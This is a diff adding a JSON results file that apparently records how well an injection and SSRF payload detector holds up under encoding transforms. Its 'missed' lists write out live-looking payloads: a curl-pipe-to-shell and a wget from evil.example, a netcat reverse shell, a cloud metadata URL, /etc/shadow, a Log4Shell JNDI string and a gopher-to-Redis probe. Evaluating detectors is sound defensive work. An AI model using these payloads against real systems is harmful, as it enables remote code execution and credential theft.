@@ -1,0 +1,79 @@
+{
+ "per_transform": {
+  "plain": {
+   "detected": 14,
+   "total": 22,
+   "missed": [
+    "$(curl evil.example/x.sh | sh)",
+    "`wget http://evil.example/p`",
+    "127.0.0.1 && nc -e /bin/sh 10.0.0.5 4444",
+    "http://169.254.169.254/latest/meta-data/",
+    "file:///etc/shadow",
+    "${jndi:ldap://evil.example/a}",
+    "{{7*7}}",
+    "gopher://127.0.0.1:6379/_INFO"
+   ]
+  },
+  "mixedcase": {
+   "detected": 17,
+   "total": 22,
+   "missed": [
+    "$(curl evil.example/x.sh | sh)",
+    "`wget http://evil.example/p`",
+    "127.0.0.1 && nc -e /bin/sh 10.0.0.5 4444",
+    "http://169.254.169.254/latest/meta-data/",
+    "file:///etc/shadow"
+   ]
+  },
+  "upper": {
+   "detected": 22,
+   "total": 22,
+   "missed": []
+  },
+  "urlenc": {
+   "detected": 22,
+   "total": 22,
+   "missed": []
+  },
+  "double-urlenc": {
+   "detected": 22,
+   "total": 22,
+   "missed": []
+  },
+  "partial-enc": {
+   "detected": 22,
+   "total": 22,
+   "missed": []
+  },
+  "sql-comment": {
+   "detected": 22,
+   "total": 22,
+   "missed": []
+  },
+  "ws-variant": {
+   "detected": 22,
+   "total": 22,
+   "missed": []
+  },
+  "null-byte": {
+   "detected": 22,
+   "total": 22,
+   "missed": []
+  },
+  "fullwidth": {
+   "detected": 22,
+   "total": 22,
+   "missed": []
+  },
+  "backslash": {
+   "detected": 22,
+   "total": 22,
+   "missed": []
+  }
+ },
+ "overall": {
+  "detected": 229,
+  "total": 242,
+  "rate": 0.9463
+ }
+}
